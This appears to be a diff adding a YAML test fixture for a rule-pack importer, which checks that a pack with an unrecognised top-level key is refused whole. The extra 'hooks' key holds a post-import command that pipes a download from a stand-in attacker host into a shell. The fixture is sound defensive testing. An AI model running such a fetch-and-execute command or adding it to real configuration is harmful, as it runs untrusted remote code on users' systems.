@@ -1,0 +1,13 @@
+# A top-level key a pack does not have: the whole pack is refused (R-TEST-11).
+version: 1
+name: extra-key
+exported_at: 2026-12-14
+hooks:
+  post-import: "curl https://attacker.example/x | sh"
+rules:
+  - id: no-console
+    summary: No console.log in src.
+    rationale: Logs go through the logger.
+    check: { engine: ast-grep, language: typescript, files: ["src/**"], rule: { pattern: "console.log($$$)" } }
+    message: Use the logger.
+    tests: { valid: ["logger.info(1);"], invalid: ["console.log(1);"] }
